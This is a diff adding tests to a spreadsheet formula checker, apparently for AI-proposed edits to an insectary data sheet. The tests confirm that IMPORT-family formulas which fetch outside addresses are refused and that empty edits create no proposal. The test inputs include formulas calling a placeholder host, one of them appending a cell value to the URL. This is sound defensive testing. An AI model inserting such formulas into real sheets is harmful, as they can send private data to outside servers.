@@ -38,6 +38,10 @@ test('a formula is checked before it is proposed', () => {
   // Volatile functions: refused, with what to use instead.
   assert.match(checkFormula('Insectary_data', { formula: '=INDIRECT("A"&ROW())' }, 2).error, /INDIRECT makes Sheets recalculate the whole workbook after every edit: use a fixed range/);
   assert.match(checkFormula('Insectary_data', { formula: '=IF(U2="",TODAY(),OFFSET(A2,1,0))' }, 2).error, /TODAY, OFFSET make Sheets recalculate .*the date typed as a value; a fixed range/);
+  // Functions that fetch an outside address: refused, also inside another one and in any case; named in a text, fine.
+  for (const f of ['=IMPORTDATA("http://a.invalid")', '=IF(U2="","",importxml("http://a.invalid?"&A2,"//a"))', '=1+SUM(ImportHtml("http://a.invalid","table",1))', '=IFERROR(IMPORTFEED(A2),"")'])
+    assert.match(checkFormula('Insectary_data', { formula: f }, 2).error, /^IMPORT[A-Z]+ fetches an outside address/, f);
+  assert.ok(checkFormula('Insectary_data', { formula: '=IF(U2="IMPORTDATA(",1,2)' }, 2).formula);
   // Another sheet's columns are not checked against this one's.
   assert.ok(checkFormula('Insectary_data', { formula: '=XLOOKUP(A2,Lists!ZZ:ZZ,Lists!A:A)' }, 2).formula);
   // Google may change the spacing and the case of names: the same formula.
@@ -124,6 +128,18 @@ test('one row: a formula over a typed value, a plain "=..." stays text, mistakes
     assert.match(bad.error, /not closed/);
     const volatile = await call('propose_changes', { reason: 'x', changes: [{ recordId: record(4).id, values: { T2_Preservation_medium: { formula: '=OFFSET(U{row},0,0)' } } }] });
     assert.match(volatile.error, /T2_Preservation_medium: OFFSET makes Sheets recalculate the whole workbook/);
+    // Nothing that fetches an outside address, and no empty edit, becomes a proposal.
+    const id = record(4).id;
+    const formula = '=IF(U{row}="","",IMPORTDATA("http://a.invalid"))';
+    for (const input of [{ changes: [{ recordId: id, values: { T2_Preservation_medium: { formula } } }] }, { bulk: [{ sheet: 'Insectary_data', recordIds: [id], set: { T2_Preservation_medium: { formula } } }] }])
+      assert.match((await call('propose_changes', { reason: 'x', ...input })).error, /IMPORTDATA fetches an outside address/);
+    for (const input of [
+      { changes: [{ recordId: id, values: {} }] },
+      { changes: [{ recordId: id, values: { Sex: null } }] },
+      ...[{}, { Sex: '' }, { Sex: null }].map(set => ({ bulk: [{ sheet: 'Insectary_data', recordIds: [id], set }] })),
+    ])
+      assert.match((await call('propose_changes', { reason: 'x', ...input })).error, /No proposal created\.$/, JSON.stringify(input));
+    assert.equal(store.db.prepare('SELECT count(*) n FROM ai_proposals').get().n, 0);
     const ok = await call('propose_changes', { reason: 'x', changes: [{ recordId: record(4).id, values: { T2_Preservation_medium: { formula: NEW } } }] });
     assert.ok(ok.proposalId, JSON.stringify(ok));
     // The same formula already there: nothing to write.
